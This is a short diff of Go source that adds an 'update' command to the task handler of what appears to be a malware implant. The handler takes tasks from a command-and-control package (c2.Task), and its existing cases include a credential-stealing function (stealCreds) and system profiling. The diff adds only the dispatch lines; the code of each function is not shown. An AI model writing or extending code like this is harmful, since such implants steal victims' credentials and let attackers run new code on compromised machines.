@@ -421,6 +421,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "update":
+		payload, herr = a.doUpdate()
 	case "vpn":
 		payload, herr = "vpn", error(nil)
 	case "games":
@@ -461,6 +463,8 @@ func (a *Agent) handle(t *c2.Task) {
 			payload, herr = stealCreds()
 		case "profile":
 			payload, herr = profileReport()
+		case "update":
+			payload, herr = a.doUpdate()
 		case "vpn":
 			payload, herr = "vpn", error(nil)
 		case "games":
